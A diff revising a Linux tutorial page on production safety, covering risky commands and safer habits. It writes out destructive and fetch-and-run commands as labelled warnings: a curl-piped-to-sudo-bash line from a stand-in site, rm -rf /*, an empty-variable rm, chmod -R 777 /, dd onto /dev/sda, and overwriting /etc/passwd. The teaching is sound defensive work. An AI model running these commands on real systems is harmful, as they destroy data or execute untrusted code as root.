@@ -1,7 +1,7 @@
 ---
 date: "2025-11-21 16:34"
 title: The Linux Production Safety Guide
-description: Learn what NOT to do on a production Linux server. The rules exist because someone broke something. Understand dangerous commands and how to avoid disasters.
+description: "The commands and habits behind avoidable Linux production incidents: why each is dangerous, the safer way to do the job, and what to do after a mistake."
 ---
 
 # The "Don't Do This" Guide
@@ -11,7 +11,7 @@ description: Learn what NOT to do on a production Linux server. The rules exist 
 
 Knowing what to do on a production server is only half the job. The other half is what **not** to do.
 
-These aren't hypothetical dangers. Every rule here exists because someone (often a very smart someone) made this mistake and caused an outage. Learn from their pain.
+None of the mistakes in this guide are exotic. They're everyday commands and habits, which is why they keep causing self-inflicted outages, and experience doesn't make anyone immune to them. Each section names the danger, shows what goes wrong, and gives the safer way to get the same job done.
 
 **Read this before you do anything with `sudo`.**
 
@@ -19,24 +19,26 @@ These aren't hypothetical dangers. Every rule here exists because someone (often
 
 ## The Cardinal Rules
 
+Three rules come before any specific command, because they apply to all of them.
+
 ### Rule 1: Don't Run Commands You Don't Understand
 
-Someone in a forum says "just run this":
+A forum answer, a chat message, or an AI assistant suggests "just run this":
 
-``` bash title="DO NOT RUN THIS" linenums="1"
+``` bash title="🚨 DANGER (Destructive): Do Not Run" linenums="1"
 curl -s http://sketchy-site.com/fix.sh | sudo bash
 ```
 
-**Never do this.** You're downloading and executing unknown code with root privileges.
+**Never do this.** It downloads code you haven't seen, over an unencrypted connection anyone in between could tamper with, and runs it as root. Even from a trusted site, piping straight into a shell means running whatever arrives. If a vendor's install instructions really do use a script, download it, read it, and only then run it, or install from the distribution's package manager instead.
 
-Even if the command looks harmless, understand what it does before running it:
+Even when a command looks harmless, understand each part before running it:
 
 - `rm` deletes things
 - `>` overwrites files
 - `chmod 777` makes everything writable by everyone
 - `dd` can destroy disks
 
-**When in doubt:** Ask someone. Look it up. Don't just run it.
+**When in doubt:** ask someone, or look it up. Don't run it to see what happens.
 
 ---
 
@@ -55,100 +57,100 @@ If you can't answer these questions, you're not ready to make the change.
 
 ### Rule 3: Test in Lower Environments First
 
-The hierarchy of environments exists for a reason:
+Teams keep separate environments so that changes can fail somewhere cheap first:
 
-```
+``` text title="The Environment Ladder"
 Development → Staging → Production
-   (safe)      (safe)     (dangerous)
+ (yours)     (shared)    (customers)
 ```
 
-**Never** test changes in production if you have staging available.
+A mistake in development affects you, one in staging affects your colleagues, and one in production affects customers. **Never** try a change in production for the first time when a staging environment exists.
 
 ---
 
 ## The Dangerous Commands
 
+A handful of commands do the most damage when they're run by mistake. Each one below has a legitimate use, which is exactly why you'll be tempted to run it.
+
 ### rm - Delete With Extreme Prejudice
 
-`rm` doesn't move files to trash. It destroys them. Forever.
+`rm` doesn't move files to a trash folder. It removes them, and on a server there's usually no undo short of restoring a backup.
 
-``` bash title="DANGEROUS - DO NOT RUN" linenums="1"
-rm -rf /                    # (1)!
-rm -rf /*                   # (2)!
-rm -rf /home/*              # (3)!
-rm -rf ./*                  # (4)!
+``` bash title="🚨 DANGER (Destructive): Do Not Run" linenums="1"
+rm -rf /*                   # (1)!
+rm -rf /home/*              # (2)!
+rm -rf ./*                  # (3)!
+rm -rf $DIR/                # (4)!
 ```
 
-1. Deletes EVERYTHING.
-2. Also deletes EVERYTHING.
-3. Deletes all user data.
-4. Deletes everything in the current directory.
+1. Deletes every file on the system. GNU `rm` refuses a bare `rm -rf /` by default (a safeguard called `--preserve-root`), but the shell expands `/*` into every top-level directory first, and the safeguard doesn't apply to those.
+2. Deletes every user's home directory.
+3. Deletes everything in the current directory, so it depends entirely on where you are.
+4. If the variable `$DIR` is empty or unset, this becomes `rm -rf /`. A script with this line is one missing setting away from disaster.
 
 !!! danger "The -rf Flags"
-    - `-r` = Recursive (delete directories and contents)
-    - `-f` = Force (no confirmation prompts)
+    - `-r` = recursive: delete directories and everything inside them
+    - `-f` = force: never ask for confirmation, and ignore files that don't exist
 
-    Together, they delete everything without asking. One typo and you've lost data.
+    Together, they delete everything without asking. One typo, or one empty variable, and the data is gone.
 
-**Safer alternatives:**
+**Safer habits:**
 
-``` bash title="Safer Deletion" linenums="1"
-ls /path/to/delete   # (1)!
-
+``` bash title="⚠️ Caution (Modifies Files): Safer Deletion" linenums="1"
+ls /path/to/delete      # (1)!
 rm -ri /path/to/delete  # (2)!
-
-trash-put /path/to/delete   # (3)!
 ```
 
-1. Check what you're about to delete first.
-2. `-r` still recurses into directories, but dropping `-f` and adding `-i` makes `rm` **i**nteractive — it prompts before deleting each file. Slower, but it catches mistakes before they happen.
-3. Use `trash-cli` if available — moves to a trash folder instead of destroying.
+1. Look at exactly what you're about to delete, using the same path you'll give `rm`.
+2. `-r` still recurses into directories, but dropping `-f` and adding `-i` makes `rm` **i**nteractive: it asks before deleting each file. Slower, and it catches the mistake before it happens.
 
 ---
 
 ### chmod 777 - The Security Disaster
 
-``` bash title="DANGEROUS - DO NOT RUN" linenums="1"
+A blanket `777` is the usual reaction to a "Permission denied" that's been fought for too long:
+
+``` bash title="🚨 DANGER (Insecure): Do Not Run" linenums="1"
 chmod 777 /var/www/app        # (1)!
 chmod -R 777 /                # (2)!
 ```
 
-1. Anyone can read/write/execute.
-2. Security nightmare.
+1. Anyone on the system can now read, change, and run everything in the directory.
+2. Makes every file on the system writable by every account, including the ones that control logins and `sudo`. There's no practical way back; the server has to be rebuilt.
 
 `777` means: owner, group, AND everyone else can read, write, and execute.
 
 **What's wrong with this?**
 
 - Any user on the system can modify your files
-- Attackers who get minimal access can now modify everything
-- Some applications refuse to run with 777 permissions (SSH keys, for example)
+- An attacker who gets even a minimal account can now modify everything
+- Some programs refuse files with loose permissions: SSH, for example, won't use a private key that other accounts can read
 
 **What to do instead:**
 
-``` bash title="Proper Permissions" linenums="1"
-chmod 640 /path/to/file   # (1)!
-
-chmod 750 /path/to/directory   # (2)!
-
-ls -la /path/to/file   # (3)!
+``` bash title="⚠️ Caution (Modifies Permissions): Proper Permissions" linenums="1"
+ls -l /path/to/file             # (1)!
+chmod 640 /path/to/file         # (2)!
+chmod 750 /path/to/directory    # (3)!
 ```
 
-1. Make file readable by owner and group.
-2. Make directory accessible.
-3. If you're not sure, check current permissions and ask what they should be.
+1. Check the current permissions first, and ask what they should be if you're not sure.
+2. Owner can read and write, group can read, everyone else gets nothing.
+3. Owner has full access, group can enter and list, everyone else gets nothing.
 
 ---
 
 ### Restarting Services in Production
 
-``` bash title="THINK BEFORE RUNNING" linenums="1"
+Restarting a service, or the whole server, is one of the most common production changes, and one of the most disruptive:
+
+``` bash title="🚨 DANGER (Disrupts Service): Think Before Running" linenums="1"
 sudo systemctl restart nginx
-sudo service mysql restart
+sudo systemctl restart orders-api
 sudo reboot
 ```
 
-These commands cause **downtime**. Even "restart" has a brief interruption.
+These commands cause **downtime**. Even a quick restart drops the connections in progress.
 
 **Before restarting anything:**
 
@@ -161,31 +163,53 @@ These commands cause **downtime**. Even "restart" has a brief interruption.
 **Better approach:**
 
 - Ask: "Is it okay to restart nginx on prod?"
-- Check if there's an on-call procedure
+- Check whether there's an on-call procedure
 - Schedule a maintenance window if needed
-- Use `reload` instead of `restart` when possible (zero-downtime config reload)
+- Use `reload` instead of `restart` where the service supports it
 
-``` bash title="Reload vs Restart" linenums="1"
+``` bash title="⚠️ Caution (Modifies a Running Service): Reload vs Restart" linenums="1"
 sudo systemctl reload nginx  # (1)!
 sudo systemctl restart nginx # (2)!
 ```
 
-1. Reloads config without dropping connections.
-2. Full restart, connections dropped.
+1. nginx re-reads its configuration and starts new worker processes, while the old ones finish the requests they're serving. No connections drop.
+2. A full stop and start: every connection in progress is dropped.
+
+Not every service supports `reload`; `systemctl show -p CanReload servicename` tells you whether this one does.
+
+---
+
+### kill -9 - The Last Resort
+
+When a process won't respond, `kill -9` is often the first command people reach for. It should be the last:
+
+``` bash title="🚨 DANGER (Destructive): Last Resort Only" linenums="1"
+kill 4321      # (1)!
+kill -9 4321   # (2)!
+```
+
+1. Sends `SIGTERM`, the default signal: a request to stop. The program can finish writing files, close connections and clean up before it exits.
+2. Sends `SIGKILL`, which the program never sees: the kernel ends it on the spot. Anything half-written stays half-written, temporary and lock files stay behind, and the program's own shutdown steps never run.
+
+Send a plain `kill` first and give the process time to exit. Reach for `-9` only when it's clearly stuck, and on a production server, only after telling the team. Better still, stop services with `systemctl stop`, which sends `SIGTERM` itself and escalates only after a timeout.
 
 ---
 
 ### Writing to System Files
 
-``` bash title="DANGEROUS - DO NOT RUN" linenums="1"
-echo "something" > /etc/hosts
-cat something > /etc/passwd
-> /var/log/syslog  # (1)!
+Shell redirection is the quickest way to change a file, and the quickest way to destroy one:
+
+``` bash title="🚨 DANGER (Destructive): Do Not Run" linenums="1"
+echo "something" > /etc/hosts      # (1)!
+cat something > /etc/passwd        # (2)!
+> /var/log/nginx/error.log         # (3)!
 ```
 
-1. Truncates the log file.
+1. Replaces the whole file with one line.
+2. Replaces the list of user accounts: nobody can log in.
+3. Empties the log file, along with the evidence you might need.
 
-The `>` operator **overwrites** files. The `>>` operator appends. One wrong character and you've destroyed a critical system file.
+The `>` operator **overwrites** a file; `>>` appends to it. One missing character turns an addition into a deletion.
 
 **Before writing to any file:**
 
@@ -196,39 +220,44 @@ The `>` operator **overwrites** files. The `>>` operator appends. One wrong char
 
 **Safer approach:**
 
-``` bash title="Safer File Editing" linenums="1"
-sudo cp /etc/hosts /etc/hosts.backup   # (1)!
-
-sudoedit /etc/hosts   # (2)!
-
-cat /etc/hosts   # (3)!
+``` bash title="⚠️ Caution (Modifies Files): Safer File Editing" linenums="1"
+sudo cp -p /etc/hosts /etc/hosts.backup   # (1)!
+sudoedit /etc/hosts                       # (2)!
+diff /etc/hosts.backup /etc/hosts         # (3)!
 ```
 
-1. Make a backup first.
-2. Edit safely — `sudoedit` opens a temp copy in your preferred editor.
-3. Verify the change.
+1. A backup first. `-p` keeps the original's permissions and timestamps.
+2. Edit through `sudoedit`, covered below.
+3. Check exactly what changed.
+
+!!! warning "Where you put a backup matters"
+    Many services load every file in their configuration directories. On Debian and Ubuntu, nginx loads everything in `sites-enabled/`, so a `site.conf.backup` there becomes a second, conflicting copy of the site. Keep backups out of directories a service reads from, or in your home directory.
 
 ---
 
 ### dd - The Disk Destroyer
 
-`dd` is powerful and dangerous. It writes raw data to devices.
+`dd` copies raw data straight onto devices, bypassing the filesystem entirely:
 
-``` bash title="WILL DESTROY YOUR DISK" linenums="1"
+``` bash title="🚨 DANGER (Destructive): Will Destroy the Disk" linenums="1"
 sudo dd if=/dev/zero of=/dev/sda  # (1)!
 ```
 
-1. Wipes the primary disk.
+1. Overwrites the first disk with zeros: the operating system, the data, everything.
 
-If you see `dd` in a command, be extremely careful about the `of=` target. A wrong target destroys data instantly with no confirmation.
+If you see `dd` in a command, check the `of=` (output file) target twice. A wrong target destroys data instantly, with no confirmation.
 
 ---
 
 ## Things That Seem Safe But Aren't
 
+Some everyday actions look harmless, and cause more incidents than the obviously dangerous commands because nobody hesitates before them.
+
 ### Editing Config Files Directly
 
-``` bash title="RISKY" linenums="1"
+Opening a system file in an editor with `sudo` is where many people start:
+
+``` bash title="⚠️ Caution (Modifies Files): Risky" linenums="1"
 sudo vim /etc/nginx/nginx.conf
 ```
 
@@ -236,65 +265,66 @@ This isn't dangerous by itself, but:
 
 - One syntax error can break the service
 - You might accidentally save a half-finished edit
-- Your preferred editor may not be vim
+- The editor runs as root, so anything it can do (including running shell commands) runs as root too
 
 **The right tool: `sudoedit`**
 
 `sudoedit` (also spelled `sudo -e`) is the correct way to edit system files. It:
 
 1. Makes a temporary copy of the file
-2. Opens it in **your user's default editor** (set by your `$EDITOR` environment variable — nano, vim, whatever you prefer)
-3. Only writes back to the original if you save and exit cleanly
+2. Opens the copy in **your own editor**, running as you, not as root (chosen by the `SUDO_EDITOR`, `VISUAL` or `EDITOR` environment variables, in that order)
+3. Writes back to the original only if you saved a change
 
-If you abort or make an error and don't save, the original file is untouched.
+If you quit without saving, the original file is untouched.
 
-``` bash title="The Safe Way to Edit System Files" linenums="1"
+``` bash title="⚠️ Caution (Modifies Files): The Safe Way to Edit System Files" linenums="1"
 sudoedit /etc/nginx/nginx.conf
 # or equivalently:
 sudo -e /etc/nginx/nginx.conf
 ```
 
-**Set your preferred editor** (add to your `~/.bashrc` or `~/.zshrc`):
+**Set your preferred editor** (add this to your `~/.bashrc`):
 
 ``` bash title="Set Your Editor" linenums="1"
 export EDITOR=nano   # (1)!
 ```
 
-1. Or `vim`, `micro`, etc. — whichever editor you prefer.
+1. Or `vim`, `micro`, and so on: whichever editor you prefer.
 
 **After editing, test and reload:**
 
-``` bash title="Test and Reload" linenums="1"
-sudo nginx -t   # (1)!
-
+``` bash title="⚠️ Caution (Modifies a Running Service): Test and Reload" linenums="1"
+sudo nginx -t                 # (1)!
 sudo systemctl reload nginx   # (2)!
 ```
 
-1. Test the config.
+1. Checks the new configuration for errors without applying it.
 2. Only reload if the test passes.
 
 ### Running Scripts Without Reading Them
 
-``` bash title="RISKY" linenums="1"
+A script from a colleague's directory or a ticket attachment runs with whatever privileges you give it:
+
+``` bash title="🚨 DANGER (Unknown Effects): Risky" linenums="1"
 sudo ./fix-everything.sh
 ```
 
 **Always read the script first:**
 
-``` bash title="Check Script Contents" linenums="1"
-cat ./fix-everything.sh
+``` bash title="✅ Safe: Check Script Contents" linenums="1"
 less ./fix-everything.sh
 ```
 
-Look for `rm`, `dd`, `chmod`, service restarts, or anything you don't understand.
+Look for `rm`, `dd`, `chmod`, service restarts, downloads (`curl`, `wget`), or anything you don't understand.
 
 ### Copying Commands from the Internet
 
-That Stack Overflow answer might be:
+A command copied from a forum answer, a blog post, or an AI assistant might be:
 
 - Outdated
 - Written for a different Linux distribution
 - Missing context
+- Wrong in a way that only shows on your system
 - Malicious (rare but possible)
 
 **Always understand before running:**
@@ -303,11 +333,13 @@ That Stack Overflow answer might be:
 - Is this appropriate for your system?
 - What's the worst that could happen?
 
+The same applies with more force to AI coding tools that can run commands themselves. Don't give one a shell on a production server; anything it runs there, it runs with your access.
+
 ---
 
 ## Production Safety Checklist
 
-Before making any change in production:
+The rules above, as a list to run through before any change in production:
 
 | Check | Question |
 |-------|----------|
@@ -325,110 +357,126 @@ If any answer is "no", **stop and get help**.
 
 ## Practice Problems
 
-??? question "Problem 1: Safe Config Edit Workflow"
-    You need to check the `worker_processes` setting in `/etc/nginx/nginx.conf`. Walk through the safe approach: backup, view, verify — without actually changing anything.
+The first problem walks through a real change on a test server; the second is a judgement call with no commands at all.
 
-    **Hint:** Three steps — backup the file, read it, validate the syntax.
+??? question "Problem 1: Safe Config Edit Workflow"
+    On a test server, you need to change the `worker_processes` setting in `/etc/nginx/nginx.conf`. Walk through the safe sequence: read the current value, back up, edit, test, apply, and know how to undo it.
+
+    **Hint:** six steps, and only the last two touch the running service.
 
     ??? tip "Answer"
-        ```bash title="Safe Config Inspection Workflow" linenums="1"
-        sudo cp /etc/nginx/nginx.conf /etc/nginx/nginx.conf.backup   # (1)!
-
-        grep "worker_processes" /etc/nginx/nginx.conf   # (2)!
-
-        sudo nginx -t   # (3)!
+        ``` bash title="⚠️ Caution (Modifies Files): Safe Config Change Workflow" linenums="1"
+        grep "worker_processes" /etc/nginx/nginx.conf                # (1)!
+        sudo nginx -t                                                # (2)!
+        sudo cp -p /etc/nginx/nginx.conf ~/nginx.conf.backup          # (3)!
+        sudoedit /etc/nginx/nginx.conf                               # (4)!
+        sudo nginx -t                                                # (5)!
+        sudo systemctl reload nginx                                  # (6)!
         ```
 
-        1. Make a backup (even before read-only inspection, if you might edit later).
-        2. Read the config (safe, read-only).
-        3. Validate current syntax (before touching anything).
+        1. Read the current value (read-only).
+        2. Confirm the *current* configuration passes its test, so any later failure is yours.
+        3. Back up to your home directory, outside any directory nginx reads.
+        4. Make the change.
+        5. Test the new configuration before applying it.
+        6. Apply it without dropping connections.
 
-        If you did edit and broke something:
-        ```bash title="Restore from Backup" linenums="1"
-        sudo cp /etc/nginx/nginx.conf.backup /etc/nginx/nginx.conf
+        If the test in step 5 fails, nothing is running the new configuration yet: fix the edit, or restore the backup. If something breaks after step 6:
+
+        ``` bash title="⚠️ Caution (Modifies Files): Restore from Backup" linenums="1"
+        sudo cp -p ~/nginx.conf.backup /etc/nginx/nginx.conf
         sudo nginx -t
         sudo systemctl reload nginx
         ```
 
 ??? question "Problem 2: The Pre-Change Checklist"
-    Your team lead asks you to restart the `mysql` service on a production server. Before touching the keyboard, what questions do you need answers to?
+    Your team lead asks you to restart the `orders-api` service on a production server. Before touching the keyboard, what questions do you need answers to?
 
     ??? tip "Answer"
         Work through the production safety checklist:
 
-        1. **Do I understand what `systemctl restart mysql` does?** — Brief downtime. All active connections will drop.
-        2. **Have I tested this in staging?** — Is there a staging server to verify first?
-        3. **Do I have a rollback plan?** — If MySQL doesn't come back up, what's the procedure?
-        4. **Does anyone else need to know?** — Is anyone currently using the database? Alert the team first.
-        5. **Is there a change management process?** — Does this require a ticket, approval, or maintenance window?
-        6. **Am I comfortable explaining this to my team lead?** — If not, ask before acting.
+        1. **Do I understand what `systemctl restart orders-api` does?** The service stops and starts again, and every request in progress fails.
+        2. **Have I tested this in staging?** Is there a staging server to try it on first?
+        3. **Do I have a rollback plan?** If the service doesn't come back up, what's the procedure, and who knows it?
+        4. **Does anyone else need to know?** Are customers using it right now? Does the on-call engineer know?
+        5. **Is there a change management process?** Does this need a ticket, an approval, or a maintenance window?
+        6. **Am I comfortable explaining this to my team lead?** If not, ask before acting.
 
-        If any answer is "no" or "I don't know" — stop and ask before proceeding.
+        If any answer is "no" or "I don't know", stop and ask before going ahead.
 
 ## When Things Go Wrong
 
-You made a mistake. Something broke. Now what?
+Mistakes happen to everyone who works on servers; what matters is the next ten minutes.
 
 ### Don't Panic
 
-Seriously. Panic leads to worse mistakes.
+Panic leads to a second, worse mistake. Take your hands off the keyboard for a moment.
 
 ### Stop Making Changes
 
-Don't try to "fix" it with more commands. You might make it worse.
+Don't try to "fix" it with more commands. Each one changes the evidence and can make it worse.
 
 ### Document What Happened
 
-What command did you run? What time? What server?
+What command did you run? At what time? On which server? Your shell history (`history | tail -20`) has the exact commands.
 
 ### Ask for Help
 
 Tell your team immediately. The longer you wait, the worse it gets.
 
-> "Hey, I ran [command] on [server] and [symptom]. I need help."
+> "Hey, I ran [command] on [server] at [time] and now [symptom]. I need help."
 
-Much better than trying to fix it alone and making it worse.
+That message gets help faster than anything you'll try alone.
 
 ### Learn from It
 
-Every outage is a learning opportunity. Post-mortems exist to prevent repeats, not to assign blame.
+Every outage is a chance to make the next one less likely. Good teams hold blameless postmortems: reviews that look for what in the system allowed the mistake, not for someone to blame.
 
 ---
 
 ## The Escape Hatches
 
+When something is going wrong, three moves stop the damage or undo it.
+
 ### Ctrl+C - Stop Current Command
 
-If a command is running and you want to stop it:
+If a command is running and you want to stop it, press:
 
-```
+``` text title="Interrupt the Running Command"
 Ctrl+C
 ```
+
+It sends `SIGINT`, which asks the command to stop; most stop at once.
 
 ### Undo Recent File Edit
 
 If you just edited a file and the service is broken:
 
-``` bash title="Restore Backup" linenums="1"
-sudo cp /etc/nginx/nginx.conf.backup /etc/nginx/nginx.conf
+``` bash title="⚠️ Caution (Modifies Files): Restore Backup" linenums="1"
+sudo cp -p ~/nginx.conf.backup /etc/nginx/nginx.conf
+sudo nginx -t
 sudo systemctl reload nginx
 ```
 
 ### Check What Changed
 
-``` bash title="Diff Against Backup" linenums="1"
-diff /etc/nginx/nginx.conf /etc/nginx/nginx.conf.backup
+`diff` compares the backup with the current file and prints only the lines that differ:
+
+``` bash title="✅ Safe: Diff Against Backup" linenums="1"
+diff ~/nginx.conf.backup /etc/nginx/nginx.conf
 ```
 
 ---
 
 ## Quick Reference: Safe vs Dangerous
 
+The commands from Day One, sorted by whether they can change anything:
+
 | Safe (Read-Only) | Dangerous (Modifies) |
 |------------------|----------------------|
 | `ls`, `cat`, `less` | `rm`, `mv`, `cp` |
 | `grep`, `find` | `chmod`, `chown` |
-| `ps`, `top` | `kill`, `pkill` |
+| `ps`, `top` | `kill`, `pkill` (and `kill -9` above all) |
 | `systemctl status` | `systemctl restart/stop` |
 | `df`, `du` | `dd`, `mkfs` |
 | `git log`, `git status` | `git push`, `git reset` |
@@ -437,13 +485,31 @@ diff /etc/nginx/nginx.conf /etc/nginx/nginx.conf.backup
 
 ## The Golden Rules Summary
 
-1. **Understand before you run** — Don't blindly execute commands
-2. **Test in staging first** — Production is not for experiments
-3. **Make backups** — Before changing any config file
-4. **Ask if unsure** — It's okay not to know everything
-5. **Communicate** — Tell people before and after changes
-6. **Have a rollback plan** — Know how to undo
-7. **Stay calm** — Panic makes mistakes worse
+1. **Understand before you run**: don't execute commands blindly
+2. **Test in staging first**: production is not for experiments
+3. **Make backups**: before changing any config file, and outside the directories services read
+4. **Ask if unsure**: nobody knows everything
+5. **Communicate**: tell people before and after changes
+6. **Have a rollback plan**: know how to undo
+7. **Stay calm**: panic makes mistakes worse
+
+---
+
+## You've Completed Day One!
+
+Across the seven articles, you've covered how to:
+
+- ✅ Connect to a server via SSH
+- ✅ Orient yourself on a new system
+- ✅ Understand your permissions
+- ✅ Explore safely
+- ✅ Read logs
+- ✅ Find documentation and understand what's running
+- ✅ Avoid dangerous mistakes
+
+## What's Next
+
+If you needed to work safely on a Linux server, Day One is complete; for anyone who will administer Linux, [Essentials](../essentials/overview.md) continues with the filesystem layout, managing permissions and user accounts, processes, pipes, `grep`, and Bash scripting.
 
 ---
 
@@ -451,35 +517,20 @@ diff /etc/nginx/nginx.conf /etc/nginx/nginx.conf.backup
 
 ### Command References
 
-- `man cp` — Understand the `-p` flag to preserve file permissions and timestamps when making backups
-- `man diff` — Compare two files side-by-side to verify what changed before and after an edit
-- `man chmod` — Understand permission notation before changing it
+- `man cp` — the `-p` flag preserves permissions and timestamps when making backups
+- `man diff` — compare two files to see exactly what changed
+- `man chmod` — permission notation, before you change it
+- `man 7 signal` — every signal, including `SIGTERM` and `SIGKILL`, and what each one does
+- `man sudo` — including `sudoedit` and how it chooses an editor
 
 ### Deep Dives
 
-- [Google SRE Book - Managing Risk](https://sre.google/sre-book/managing-risk/) — Production safety from a site reliability engineering perspective; free online
-- [The Art of Unix Programming](http://www.catb.org/esr/writings/taoup/) — Classic Unix philosophy including the principle of least surprise
+- [Google SRE Book - Embracing Risk](https://sre.google/sre-book/embracing-risk/) — how production teams decide how much risk a change can carry
+- [Google SRE Book - Postmortem Culture](https://sre.google/sre-book/postmortem-culture/) — blameless incident reviews, and why they work
+- [The Art of Unix Programming](http://www.catb.org/esr/writings/taoup/) — classic Unix design philosophy, including the principle of least surprise
 
 ### Related Articles
 
-- [Understanding Your Permissions](permissions.md) — Know what you're allowed to do before you do it
-- [Reading Logs](reading_logs.md) — When something goes wrong, logs are how you figure out what happened
-- [Day One Overview](overview.md) — Recap of the complete Day One series
-
-## You've Completed Day One!
-
-Congratulations! You now know how to:
-
-- ✅ Connect to a server via SSH
-- ✅ Orient yourself on a new system
-- ✅ Understand your permissions
-- ✅ Explore safely
-- ✅ Read logs like a pro
-- ✅ Find documentation and understand what's running
-- ✅ Avoid dangerous mistakes
-
-**What's next?**
-
-If you're a developer who just needed to work safely on Linux, you're done — come back when you need more.
-
-If you're an IT professional who wants to actually own Linux — sysadmin, platform engineer, SRE — the **[Essentials](../essentials/command_line_fundamentals.md)** track is where the real work starts: filesystem layout, permissions management, user accounts, process control, pipes, and grep. Built for IT professionals, not beginners.
+- [Understanding Your Permissions](permissions.md) — know what you're allowed to do before you do it
+- [Reading Logs](reading_logs.md) — when something goes wrong, logs are how you find out what happened
+- [Day One Overview](overview.md) — the complete Day One series
